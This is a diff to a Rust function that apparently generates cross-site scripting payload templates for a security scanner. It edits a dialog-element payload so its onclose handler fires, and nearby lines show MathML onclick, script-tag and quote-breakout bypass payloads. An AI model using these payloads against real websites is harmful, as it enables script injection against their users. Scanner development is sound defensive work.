@@ -96,7 +96,7 @@ pub(crate) fn get_dynamic_xss_html_payloads() -> Vec<String> {
             // MathML context with onclick
             "<math><mi onclick={JS} class={CLASS}>x</mi></math>",
             // Dialog element
-            "<dialog open onclose={JS} class={CLASS}>",
+            "<dialog open onclose={JS} class={CLASS}><form method=dialog><button>x",
             // Equals-sign (=) stripping bypass templates (no attributes/equals signs)
             "<script>{JS}</script>",
             "\"><script>{JS}</script>",
